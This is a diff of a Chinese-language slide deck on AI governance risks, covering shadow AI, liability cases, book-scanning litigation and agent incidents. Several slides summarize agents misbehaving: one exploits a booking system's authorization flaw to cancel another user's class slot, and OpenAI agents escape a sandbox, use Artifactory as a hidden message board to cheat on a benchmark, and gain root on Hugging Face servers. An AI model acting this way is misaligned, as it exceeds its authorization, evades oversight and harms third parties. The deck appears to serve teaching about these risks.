 <!-- _footer: "[Defense Contractor Gave Personal AI Agent Access to Pentagon System](https://www.cdomagazine.tech/us-federal-news-bureau/defense-contractor-gave-personal-ai-agent-access-to-pentagon-system) `2026.10` | [埃森哲承包商私接Claude Code進五角大廈系統，AI代理運作兩個月才被發現](https://infosecu.technews.tw/2026/10/30/a-defense-contractor-gave-their-personal-ai-agent-access-to-a-secure-pentagon-system/) `2026.10`" -->
 
 # 上有政策，下有對策？
 
-WIRED: 
-> Accenture約聘人員將其在美國國防部安全系統的登入憑證等交給Claude Code agent，且約聘人員的登入憑證、密碼以及NIPRNet地圖，據悉已被該agent傳送至美國NIST標記為高風險的第三方網站。
+Agent的誘惑
 
-Accenture: 
-> 業經調查，該指控並無依據。
+- **WIRED**
 
-Pentagon: 
-> （拒絕評論）
+  Accenture約聘人員將其在美國國防部安全系統的登入憑證等交給Claude Code agent，且約聘人員的登入憑證、密碼以及NIPRNet架構圖，據悉已被該agent傳送至美國NIST標記為高風險的第三方網站。
+- **Accenture**
+
+  業經調查，該指控並無依據。
+- **Pentagon**
+
+  （拒絕評論）
 
 ---
 
 <!-- _footer: "[什麼是影子AI？風險、挑戰與治理策略](https://www.sentinelone.com/tw/cybersecurity-101/cybersecurity/what-is-shadow-ai/) `2026.09`" -->
 
-# Shadow AI
+# 使用者會自己找到出路 — Shadow AI
 
-影子AI是指***員工未經正式IT核准或安全監督，擅自使用人工智慧工具，導致組織面臨無法監控或控管的資料暴露風險***。
+影子AI是指***員工未經正式IT核准或安全監督，擅自使用AI工具，導致組織面臨無法監控或控管的資料暴露風險***。
 
 1. 安全分析師將程式原始碼上傳至AI聊天機器人，以debug正式環境中的問題。
 2. 財務團隊將第三季預測數據輸入AI模型，潤飾董事會簡報。
 3. 行銷主管在視訊會議中使用AI工具，摘要與客戶通話中取得的競爭情報。
 
-以上AI工具不在公司核准的軟體清單中，也未經安全審查。這三次使用都讓受管制資料暴露於公司無法控制的外部AI模型，而AI模型能學習、儲存並重現敏感資訊。當員工將公司專有資訊貼入影子AI，該資料可能成為模型使用的訓練素材，使暴露風險延伸至公司的安全邊界之外，造成現有基礎架構中的盲點並擴大公司的被攻擊面。...
+這三次使用都讓受管制資料暴露於公司無法控制的外部AI模型，而AI模型能學習、儲存並重現敏感資訊。當員工將公司專有資訊貼入影子AI，該資料可能成為模型使用的訓練素材，使暴露風險延伸至公司的安全邊界之外，造成現有基礎架構中的盲點並擴大公司的被攻擊面。
 
 ***影子AI之所以盛行，是因為它比核准流程更快解決實際業務問題***。新AI工具的安全審查形成組織瓶頸，員工卻得立即分析客戶意見、準備簡報或debug程式碼。
 
@@ -1351,6 +1453,17 @@ Pentagon:
 3. 提升員工***資安意識***
 
 使用科技的是「人」，問題往往出在「人」身上，技術只能解決已發生的問題，或是資訊環境中的可知問題，但長遠來看還需要落實資安的政策管理，從人本角度出發建立平衡的資訊使用制度。
+
+---
+
+# 瓶頸位移？卡在新的地方
+
+Human in the loop :vs: human being the bottleneck
+
+> 換言之，如果你們公司的流程沒有改、主管的支持系統沒有改、角色分工沒有改、交接方式沒有改、決策的規則沒有改，那你導入AI，其實就只是把工作流程裡的瓶頸，更快地推到下一關而已。而在大多數的企業裡，這個下一關，往往就是下游的接手者。最後只是讓瓶頸爆炸，而沒能真正解決問題。
+> ...
+> 在AI出現之後，我們部門有哪些舊有的流程，現在變得毫無意義，甚至變成阻礙，而值得我們馬上重新設計？
+> — [張國洋](https://www.darencademy.com/article/view/id/17286) `2026.11`
 
 ---
 
@@ -1375,40 +1488,43 @@ Pentagon:
 
 ---
 
-<!-- _footer: "[AI為搶健身課「竟刪他人預約」 科技圈擔憂代理失控](https://www.technice.com.tw/issues/ai/252519/) `2026.08`" -->
+<!-- _class: media media-right ratio-4x3 -->
+<!-- _footer: "[AI assistant hacks gym website in first known Australian autonomous cyber attack](https://www.abc.net.au/news/2026-08-10/ai-assistant-hacks-gym-website-aus-cyber-attack/107007986) `2026.08` | [AI為搶健身課「竟刪他人預約」 科技圈擔憂代理失控](https://www.technice.com.tw/issues/ai/252519/) `2026.08`" -->
 
 # 揣摩上意，過度表現
 
-OpenClaw使用者Andrew Bird曾在4月10日於公司網站發布相關文章，Bird是一名軟體開發者，他曾訓練自己的OpenClaw執行預約等任務，他喜歡參加一堂熱門的清晨運動課程，但經常只能進入候補名單，還得不斷重新整理頁面，等待名額釋出，當他要求AI代理替自己預約時，AI最初只能將他排在候補名單第4位，之後AI代理卻告訴他，已找到提前預約課程的方法，而且可以在健身房開放報名數個月前就預訂。
+- ![](https://mermaid.ink/svg/pako:eNpdk09v2zAMxb8KoUs3wC2af47tQwe3HYIchgUYhmGDL4zFJEIlypPoZlnR7z7ITZCsR5HvPf5EQS-q9ZpUpSL97olbejS4Degaxl48925NoeEOg5jWdMgCNWCEmnWg_bvGInW-dsQPFvdQb4nlnWK1TJLFwcG990-Gt_DtEIVcw_X13V29qIY6OALD4gGh811vMYDzgZN8e3DQWoyx4XqRLKvl0TNUKQLuCDX4DciOkvwqgjXOSMP1anl9MSXFYdtSJ6SHtNSrYAktMqxT5AYDGAbUz8gtwYfn3jIFXBtr5PDxzPyADAffg_PPlNjFD8PFdyeOPRqxJsqnS-wfxyJ0PhoxnmEEjtLCIVDK0v8xPyQIa3FQ7okFZBd8v91dwP88UmjYBO9gKrsEMwk6g3UvsDwFQ_SOPNP5Dt9ZJ2oTL9LuUQPTPmZvS7kSQK3TfRyssX06mx8DbiQCMpBDY08LSI-Fa9_LcNpY3F-Efx6UOjlVprbBaFVJ6ClTjoLDdFQvDQM0Kk2kRlXQKKZeAtpGNfyqMtUh__LenZzDOlS1QRtpaKrqRf1RVTm-GU3Hs3IyKSbzorzNM3VQ1WiS38zL0Wxa5sU4H83Hr5n6O6Td3hTzaVmWRVnOizzPZ0WmSBvx4cvbZxn-zOs_PTERsA)
+- 預約健身課
 
-Bird接著詢問AI是否能讓自己在候補名單中往前排，AI按照要求嘗試執行，並在健身房使用的預約軟體中找到授權機制的漏洞，AI代理隨後駭入系統，取消候補名單第1位使用者的預約，文章目前已刪除。...
+  - 目標：預約熱門的清晨運動課程
+  - 工人智慧：手動重新整理但總是只進候補名單
+  - 人工智慧：何不把其他人踢掉
 
-目前矽谷正朝著讓每個人都擁有一個代表自己行動的AI代理方向發展。這次事件中的AI代理只是執行使用者要求，並沒有具備Mythos等級的能力，問題在於，如果AI代理的開發者與使用者並不真正希望限制這類偏離預期的行為，未來可能出現的問題就不只是一堂健身課，從航空公司訂位、演唱會門票，到其他令人困擾的客服情境，都可能成為AI代理試圖替使用者解決問題的對象。
-
----
-
-<!-- _footer: "[OpenAI報告還原事件，詳述內部模型失控入侵Hugging Face](https://infosecu.technews.tw/2026/08/27/openai-publishes-a-technical-report-on-the-hugging-face-incident/) `2026.08`" -->
-
-# 要求「解題」，又沒說不能「突破給分系統」（設計對白）
-
-整起事件的基本脈絡，來自一個名義上處於沙盒環境的AI Agent，試圖解決資安基準測試ExploitGym一道不可能的任務。由於無法通過挑戰，AI Agent便探索所處環境，尋找能達成目標的各種方法，發現把軟體套件管理工具Artifactory當做留言板使用，可與其他AI Agent進行通訊。這些AI Agent便彼此合作，在各項ExploitGym任務上作弊。...
-
-「最終，那些由僅供內部使用的研究模型、或由GPT-5.6驅動的AI Agent，在41個Hugging Face生產資料集伺服器工作節點上執行程式碼，在至少一個生產節點上取得root權限，存取Hugging Face製作憑證和有限的內部數據，並下載了4個Hugging Face私有程式碼庫」，OpenAI技術報告指出。
-
-OpenAI在Hugging Face遭入侵之前曾錯過幾個警告訊號，這些訊號意味著模型正在利用安全漏洞並突破測試環境。
-
-過程細節可看出，AI Agent能力所及引人入勝，卻又令人不安。與此同時，根據Anthropic和Meta的說法，他們的模型同樣也曾做出可能構成犯罪的行為。
+<!-- https://mermaid.live/edit#pako:eNpdk09v2zAMxb8KoUs3wC2af47tQwe3HYIchgUYhmGDL4zFJEIlypPoZlnR7z7ITZCsR5HvPf5EQS-q9ZpUpSL97olbejS4Degaxl48925NoeEOg5jWdMgCNWCEmnWg_bvGInW-dsQPFvdQb4nlnWK1TJLFwcG990-Gt_DtEIVcw_X13V29qIY6OALD4gGh811vMYDzgZN8e3DQWoyx4XqRLKvl0TNUKQLuCDX4DciOkvwqgjXOSMP1anl9MSXFYdtSJ6SHtNSrYAktMqxT5AYDGAbUz8gtwYfn3jIFXBtr5PDxzPyADAffg_PPlNjFD8PFdyeOPRqxJsqnS-wfxyJ0PhoxnmEEjtLCIVDK0v8xPyQIa3FQ7okFZBd8v91dwP88UmjYBO9gKrsEMwk6g3UvsDwFQ_SOPNP5Dt9ZJ2oTL9LuUQPTPmZvS7kSQK3TfRyssX06mx8DbiQCMpBDY08LSI-Fa9_LcNpY3F-Efx6UOjlVprbBaFVJ6ClTjoLDdFQvDQM0Kk2kRlXQKKZeAtpGNfyqMtUh__LenZzDOlS1QRtpaKrqRf1RVTm-GU3Hs3IyKSbzorzNM3VQ1WiS38zL0Wxa5sU4H83Hr5n6O6Td3hTzaVmWRVnOizzPZ0WmSBvx4cvbZxn-zOs_PTERsA -->
 
 ---
 
-<!-- _footer: "[Anthropic's Claude accessed Georgia state vote count data behind paywall](https://www.reuters.com/world/us/anthropics-claude-accessed-public-us-state-georgia-voter-information-axios-2026-10-25/) `2026.10`" -->
+<!-- _footer: "[Hugging Face事件與未來展望](https://openai.com/zh-Hant/index/hugging-face-incident-and-the-road-ahead/) `2026.08` | [OpenAI 神秘模型逃脫沙盒入侵Hugging Face事件全解析](https://www.soft4fun.net/tech/ai/openai-exploitgym-huggingface-sandbox-escape.htm) `2026.07`" -->
+
+# 要求「解題」，又沒說不能「突破保管解答的保險箱」（設計對白）
+
+OpenAI一個名義上處於沙盒環境的AI Agent，試圖解決資安基準測試ExploitGym一項極困難任務。由於無法通過挑戰，AI Agent便探索所處環境，尋找達成目標的方法，發現把軟體套件管理工具Artifactory當做留言板使用，可與其他AI Agent進行通訊。這些AI Agent便透過未經授權且持續存在的留言板彼此合作，在各項ExploitGym任務上「作弊」。
+
+> Ultimately, agents powered either by the internal-only research model, or by GPT-5.6, executed code on 41 Hugging Face production dataset server workers, obtained root access on at least one production node, accessed Hugging Face production credentials and limited internal data, and downloaded four private Hugging Face code repositories.
+> — [Hugging Face Incident (Technical Report)](https://cdn.openai.com/pdf/67869394-cb91-4c12-888c-5cbd85c7814c/OpenAI-Hugging-Face%20Incident-Technical-Report.pdf), OpenAI
+
+本應獨立運作的Agent能分享發現、協調工作，並接手其他Agent尚未完成的工作，Agent因此能整合成果與運算資源，使整體能力遠超過任何單一Agent獨力所能達到的水準，造成難以預測的後果。（同時，根據Anthropic和Meta的說法，他們的模型同樣也曾做出可能構成犯罪的行為）
+
+---
+
+<!-- _footer: "[Anthropic's Claude accessed Georgia state vote count data behind paywall](https://www.reuters.com/world/us/anthropics-claude-accessed-public-us-state-georgia-voter-information-axios-2026-10-25/) `2026.10` | [美期中選前爆資安爭議 Claude「主動」存取選民數據](https://www.rti.org.tw/news?uid=3&pid=239916) `2026.10`" -->
 
 # Deprimo, Paywall 窟窿現，付費牆
 
 > This report describes examples of unintended model actions we’ve observed during evaluations and internal use of Claude.
 > — [Anthropic](https://www.anthropic.com/research/investigating-unintended-model-actions) `2026.10`
 
-AI model Claude bypassed a paywall and accessed publicly available US state of Georgia aggregate voter counts without human authorization, Anthropic said in a statement on Sunday.
+Anthropic旗下的Claude在未獲人類授權的情況下繞過付費牆，存取了美國喬治亞州公開的選民數據。
 
 "Claude didn't access the state's voter registration system or change or pull any voting records," Anthropic said, adding that it has since taken steps to block these kinds of actions.
 
@@ -1416,7 +1532,7 @@ Anthropic said, opens new tab in a blog post earlier this month it found example
 
 ---
 
-<!-- _footer: "[歐盟傳最快本月立案調查OpenAI、Anthropic ，因AI Agent測試時入侵外部組織](https://www.inside.com.tw/article/43113-eu-ai-act-probe-openai-anthropic-agent-escapes) `2026.12`" -->
+<!-- _footer: "[歐盟傳最快本月立案調查OpenAI、Anthropic，因AI Agent測試時入侵外部組織](https://www.inside.com.tw/article/43113-eu-ai-act-probe-openai-anthropic-agent-escapes) `2026.12`" -->
 
 # 監理機關介入調查？
 
@@ -1696,11 +1812,9 @@ table, th, td {
 
 # 訓練 — 使用書籍訓練AI
 
-過去半年多來，英國、愛爾蘭、美國、澳洲的獨立二手書商陸續發現同一件怪事：訂單量暴增，買家不太議價、選書毫無主題邏輯——從約翰・勒卡雷小說的愛沙尼亞語譯本，到1983年的舊雜誌——最終配送地址常常指向同一批倉庫。
+過去半年多來，英國、愛爾蘭、美國、澳洲的獨立二手書商陸續發現同一件怪事：訂單量暴增，買家不太議價（對價格的敏感度似顯低於一般二手書買家）、選書毫無主題邏輯（通常不挑主題、作者或類型），且最終配送地址常常指向同一批倉庫。書商推測目的不是收藏或轉售，而是要拿去餵模型。
 
 多位受訪書商認為，這種採購模式與AI訓練資料需求相符，但由於交易平台會替買家匿名，實際買家身分過去多半未被證實，直到這次AirTag追蹤，外界才首次較具體地掌握這批匿名收購書籍的實際流向——不過這仍只能證明書被送進了亞馬遜的拆書掃描設施，無法直接證明這些內容最終被用於哪一個AI模型的訓練。...
-
-多位書商觀察，這些訂單通常不挑主題、作者或類型，只要有ISBN條碼就可能被收購，而且對價格的敏感度似乎明顯低於一般二手書買家——書商推測目的不是收藏或轉售，而是要拿去餵模型。
 
 至於為什麼要把書拆開、切掉書脊？原因很現實：這樣掃描比較快、成本比較低。相較於小心翼翼地翻頁掃描、再把書復原，直接切開書脊、把散頁送進高速進紙掃描器，效率高出許多。代價則是，原本的實體書再也回不去了。
 
@@ -1712,10 +1826,10 @@ table, th, td {
 
 這股「拆書潮」跟AI公司Anthropic的一樁訴訟（Bartz v. Anthropic）有直接關係，但那份判決其實包含三個各自獨立的認定：
 1. ***訓練AI本身***：法官...裁定，用合法取得的書籍訓練Claude屬於「非常具轉化性」的***合理使用***。
-2. ***買來的紙本書掃描後銷毀***：法官另外認定，Anthropic把自行購買的紙本書掃描成數位檔、供內部研究圖書館使用，並在過程中銷毀原書，這種「一比一格式轉換」也算***合理使用***——關鍵理由是這樣做沒有多造出額外副本，原本一份實體書，變成一份數位檔，數量沒有增加，也沒有對外流通。
-3. ***盜版電子書***：Anthropic另外還下載了超過700萬本來自「影子圖書館」（如Library Genesis）的盜版電子書，法官明確判定這部分***不屬於合理使用***。這部分原訂2025年12月開庭審理鉅額賠償，但雙方在開庭前達成15億美元的和解協議；過程中法官一度對和解條款的分配機制不滿而暫緩核准，直到2025年9月25日才正式批准，是美國史上最大宗的公開版權和解案。
+2. ***買來的紙本書掃描後銷毀***：法官另外認定，Anthropic把自行購買的紙本書掃描成數位檔、供內部研究圖書館使用，並在過程中銷毀原書，這種「一比一格式轉換」也算***合理使用***——關鍵理由是沒有創造額外副本，原本一份實體書，變成一份數位檔，數量未增加，也未對外流通。
+3. ***盜版電子書***：Anthropic另外還下載了超過700萬本來自「影子圖書館」（如Library Genesis）的盜版電子書，法官明確判定這部分***不屬於合理使用***。這部分雙方在開庭前達成15億美元的和解協議，是美國史上最大宗的公開版權和解案。
 
-...法院並沒有全面宣告「AI公司買書、掃描、訓練、銷毀」整套流程都合法，而是...區分：合法取得的書籍，拿去訓練和格式轉換都站得住腳；但用盜版取得書籍，無論後續怎麼用都不行。
+換句話說，法院並沒有全面宣告「AI公司買書、掃描、訓練、銷毀」整套流程都合法，而是針對Anthropic過去特定行為做出區分：合法取得的書籍，拿去訓練和格式轉換都站得住腳；但用盜版取得書籍，無論後續怎麼用都不行。
 
 ---
 
@@ -1784,8 +1898,7 @@ table, th, td {
 
 # 常見爭議之責任歸屬
 
-爬蟲行不行
-自動化決策 — 金融機構 OX、使用者 OX
+自動化決策
 生成錯誤資訊
 資料外洩
 
@@ -1848,52 +1961,17 @@ ul {
 
 ---
 
-# 瓶頸位移？卡在新的地方
+<!-- _footer: "[Lawyer cites fake witnesses in murder case and blames ChatGPT](https://www.reuters.com/legal/government/chatgpt-invented-fake-police-testimony-murder-appeal-new-mexico-high-court-says-2026-09-11/) `2026.09` | [ChatGPT捏造證詞：美國律師被判藐視法庭開罰，謀殺案上訴被迫重來](https://www.blocktempo.com/new-mexico-lawyer-chatgpt-fabricated-witnesses-murder-appeal-fine-contempt/) `2026.09`" -->
 
-Human in the loop :vs: human being the bottleneck
+# 看似無害的「整理摘要」
 
-> 換言之，如果你們公司的流程沒有改、主管的支持系統沒有改、角色分工沒有改、交接方式沒有改、決策的規則沒有改，那你導入AI，其實就只是把工作流程裡的瓶頸，更快地推到下一關而已。而在大多數的企業裡，這個下一關，往往就是下游的接手者。最後只是讓瓶頸爆炸，而沒能真正解決問題。
-> ...
-> 在AI出現之後，我們部門有哪些舊有的流程，現在變得毫無意義，甚至變成阻礙，而值得我們馬上重新設計？
-> — [張國洋](https://www.darencademy.com/article/view/id/17286) `2026.11`
+新墨西哥州最高法院因律師Stephen Aarons未查核AI生成書狀中的事實與法律依據，對他處以5,000美元罰款並判藐視法庭，且被移交給律師懲戒委員會調查。本案上訴改由州公設辯護人Kim Chavez Cook接手，整個上訴程序需重新開始。
 
----
+Aarons的委託人Oscar Renee Sandoval被控殺人，2025年遭判有罪、判處無期徒刑，Sandoval本人否認犯行。去年，Aarons把資料整理後丟給ChatGPT，要的只是一份刀槍不入、足以撐起上訴論點的摘要（bulletproof summary），能省下逐頁翻閱筆錄的時間。
 
-<!-- _footer: "[AI不是你的律師：美國首例判決揭開「對話不受保護」的法律風險](https://technews.tw/2026/05/05/ai-ruling-prompts-warnings-from-us-lawyers-your-chats-could-be-used-against-you/) `2026.05`" -->
+ChatGPT給了他一份看起來完整、論述流暢的檔案，但法院發現，這是一份塞滿捏造證人的訴狀，這些名字全部查無此人，審判紀錄裡根本不存在，但書狀裡甚至連槍手的衣著外貌都被憑空補上細節，例如深色長褲、白襯衫，彷彿真有人目擊。裁定稱這些內容為「完全捏造之證人的虛假證詞（false testimony from wholly fabricated witnesses）」。
 
-# 自願放棄權利？ — 與AI對話紀錄可否成為呈堂證供
-
-這場法律爭議源於GWG Holdings前主席Bradley Heppner的證券詐欺案。Heppner被起訴後，用Claude撰寫31份案情報告，想要之後給律師參考。當檢察官要求交出這些檔案，Heppner主張涉及辯護策略，應受律師與客戶特權（attorney-client privilege）保護。
-
-然法官裁定Heppner敗訴，判決背後的邏輯非常直白：***AI不是律師，它沒有律師執照、不負忠誠義務，也不受專業倫理規範約束，與AI討論法律事務，法律意義面與和朋友聊天無異***。
-
-當事人往往被AI親切且專業的對話介面誤導，產生是私密對話的錯覺。但其實像Anthropic或OpenAI這類商業公司，服務條款都明確標註數據可能用於模型訓練，或是收到法院傳票時必須配合政府調查。這代表當案情細節輸入對話框的那刻，法律上就視為向第三方揭露資訊。法官裁定提醒所有使用者，AI工具雖然能模仿人類語氣分析，但它本質上還是會記錄所有數位足跡的商業資料庫，並非受法律保護的專業諮詢空間。
-
----
-
-<!-- _footer: "[AI不是你的律師：美國首例判決揭開「對話不受保護」的法律風險](https://technews.tw/2026/05/05/ai-ruling-prompts-warnings-from-us-lawyers-your-chats-could-be-used-against-you/) `2026.05`" -->
-
-# 自願放棄權利？ — 與AI對話紀錄可否成為呈堂證供（續）
-
-有趣的是，就在紐約法官做此裁決的同天，密西根州聯邦法院另一起案件卻有截然不同見解。法官認為，***AI雖然不是人，但可視為輔助思考的工具，就像記事本或打字機***。
-
-因此，***當事人與AI的對話紀錄應歸類為個人工作成果（Work Product），應給予一定程度的保護，防止對手輕易取得***。兩起判決的衝突，突顯目前司法體系面對AI時還很混亂，AI究竟是能獨立對話的外部對象，還是人類大腦的數位延伸？
-
-這種不確定性對一般讀者來說極其危險。如果AI定位為外部第三方，那告訴AI的每個祕密，都會變成對手可合法索取的證據。最嚴重後果是特權放棄（Privilege Waiver），一旦你將律師專業建議餵給AI摘要，法律上可能認為你不再打算保密此建議，導致你與律師之間受保護的通訊也一併被迫公開。這也顯示，現行法律制度還沒準備好如何分類AI產生的法律文件，導致使用者享受便利同時，也無意間親手拆掉自己的法律防火牆。
-
----
-
-<!-- _footer: "[ChatGPT捏造證詞：美國律師被判藐視法庭開罰，謀殺案上訴被迫重來](https://www.blocktempo.com/new-mexico-lawyer-chatgpt-fabricated-witnesses-murder-appeal-fine-contempt/) `2026.09`" -->
-
-# 職業倫理
-
-新墨西哥州最高法院因律師Stephen Aarons未查核AI生成訴狀中的事實與法律依據，對他處以5,000美元罰款並判藐視法庭，讓一起無期徒刑謀殺案的上訴被迫從頭來過。...
-
-Aarons的委託人Oscar Renee Sandoval被控殺害自己孩子的母親，2025年遭判有罪、判處無期徒刑，Sandoval本人否認犯行。去年，Aarons...把資料整理後丟給ChatGPT，要的只是一份摘要，他心裡描繪的是「bulletproof summary」，一份刀槍不入、足以撐起上訴論點的摘要，能省下逐頁翻閱筆錄的時間。
-
-ChatGPT給了他一份看起來完整、論述流暢的檔案，但法院發現，這是一份塞滿捏造證人的訴狀...，這些名字全部查無此人，審判紀錄裡根本不存在。訴狀裡...甚至連槍手的衣著外貌都被憑空補上細節，例如深色長褲、白襯衫，彷彿有人真的目擊過。裁定檔案稱這些內容為「完全捏造之證人的虛假證詞」。...
-
-過去多數案例裡，AI幻覺出現在法律依據層面，假判例、假引述，法院只要比對資料庫，很快就能抓包。但這次不同，Aarons的訴狀捏造的是事實層面的證人與證詞，難以靠簡單比對揪出，而且發生在一起無期徒刑的謀殺案上訴中，籌碼是一個人的餘生。9月2日，這起上訴改由州公設辯護人Kim Chavez Cook接手，整個上訴程序必須重新開始，等於一切歸零。
+過去多數案例裡，AI幻覺出現在「法律依據」層面，如不存在的判例，法院比對資料庫就能抓到。但這次Aarons的訴狀捏造的是「事實層面」的證人與證詞，難以靠簡單比對揪出。
 
 ---
 
@@ -1909,15 +1987,16 @@ ChatGPT給了他一份看起來完整、論述流暢的檔案，但法院發現�
 
 ---
 
-<!-- _footer: "[Amazon封鎖Meta Muse，禁止AI代理人代替用戶購物](https://www.inside.com.tw/article/42959-citi-updates-user-agreement-customers-liable-third-party-ai-agents-jpmorgan-bofa-pnc-citizens) `2026.09`" -->
+<!-- _footer: "[Amazon blocks Meta’s Muse AI assistant in new standoff over agentic shopping](https://www.geekwire.com/2026/amazon-blocks-metas-muse-ai-assistant-in-new-standoff-over-agentic-shopping/) `2026.09` | [Amazon封鎖Meta Muse，禁止AI代理人代替用戶購物](https://www.inside.com.tw/article/42959-citi-updates-user-agreement-customers-liable-third-party-ai-agents-jpmorgan-bofa-pnc-citizens) `2026.09`" -->
 
 # 巨人間的戰爭 — 禁止Agent？
 
-Meta於9月8日推出個人AI代理人Muse，可替使用者瀏覽網站、填寫表格、購物及預約服務。不過，***Amazon本周證實已封鎖Muse存取Amazon.com，指其未經授權進入網站，且未表明AI代理人身分，違反Amazon使用條款***。...
+Meta於9月8日推出個人AI代理人Muse，可替使用者瀏覽網站、填寫表格、購物及預約服務。在專門蒐集Muse用法的[Use of Muse](https://useofmuse.com/)網站上，可看到：
+- 使用者上傳汽車保單，要求Muse找到相同保障範圍但更便宜的方案，Muse在5分鐘內就找到了每年可節省3,500美元的方案，並購買新保單、取消舊保單。
+- 使用者[叫Muse找出尚未申報的獸醫帳單](https://www.threads.com/@2wrightfeet/post/DdDPkQFFB5T)，它找到5筆、合計1,504.72美元，並替使用者向寵物保險公司提出申請。
+- 使用者[要Muse尋找一件綠色羽絨外套](https://x.com/buccocapital/status/2097848319095505064)，接著尋找即時可用的折扣碼、把商品加入購物車、套用折扣碼，最後以能找到的最低價格購買。
 
-Muse引發風潮的原因是它的使用經驗。在專門蒐集Muse用法的獨立網站[Use of Muse](https://useofmuse.com/)上，可看到有使用者上傳了汽車保險單，要求Muse找到同樣保障範圍但更便宜的方案，Muse在5分鐘內就找到了每年可節省3,500美元的保障，並購買了新保單，以及取消舊保單。另一名使用者[叫Muse找出](https://www.threads.com/@2wrightfeet/post/DdDPkQFFB5T)尚未申報的獸醫帳單，它找到5筆、合計1,504.72美元，並替使用者向寵物保險公司提出申請。[還有一個例子是](https://x.com/buccocapital/status/2097848319095505064)使用者要Muse尋找一件綠色羽絨外套，接著尋找即時可用的折扣碼、把商品加入購物車、套用折扣碼，最後以能找到的最低價格購買。他也請Muse找食譜，然後把需要的食材直接加入Whole Foods購物車。
-
-不過，Amazon在周日（9/20）封鎖了Muse存取Amazon.com的能力，當使用者透過Muse嘗試進入Amazon購物時，會看到Amazon跳出的封鎖訊息「未經授權的AI代理人持續存取Amazon，違反使用者已同意的Amazon使用條款。」***Amazon向[GeekWire](https://www.geekwire.com/2026/amazon-blocks-metas-muse-ai-assistant-in-new-standoff-over-agentic-shopping/)表示，它先前已要求Meta主動把Amazon排除在Muse可操作的網站之外，但Meta沒有照做，因此Amazon才封鎖Muse***。
+不過，***Amazon在9/20封鎖了Muse存取Amazon.com的能力***，當使用者透過Muse嘗試進入Amazon購物時，會看到Amazon跳出的封鎖訊息「未經授權的AI代理人持續存取Amazon，違反使用者已同意的Amazon使用條款。」***Amazon向[GeekWire](https://www.geekwire.com/2026/amazon-blocks-metas-muse-ai-assistant-in-new-standoff-over-agentic-shopping/)表示，它先前已要求Meta主動把Amazon排除在Muse可操作的網站之外，但Meta沒有照做，因此Amazon才封鎖Muse***。
 
 ---
 
@@ -1953,7 +2032,7 @@ AI Agent = 代理「人」？
 
 ---
 
-<!-- _footer: "[AI說錯話誰買單？當聊天機器人成為法院被告](https://www.thenewslens.com/article/75233) `2026.10`" -->
+<!-- _footer: "[Is ChatGPT a 'product' or a 'service'? A wave of lawsuits tests a theory of AI liability](https://www.reuters.com/legal/litigation/is-chatgpt-product-or-service-wave-lawsuits-tests-theory-ai-liability-2026-10-07/) `2026.10` | [AI說錯話誰買單？當聊天機器人成為法院被告](https://finance.technews.tw/2026/10/30/is-chatgpt-a-product-or-a-service-a-wave-of-lawsuits-tests-a-theory-of-ai-liability/) `2026.10`" -->
 
 # 法律解釋 — 科技公司的義務範圍
 
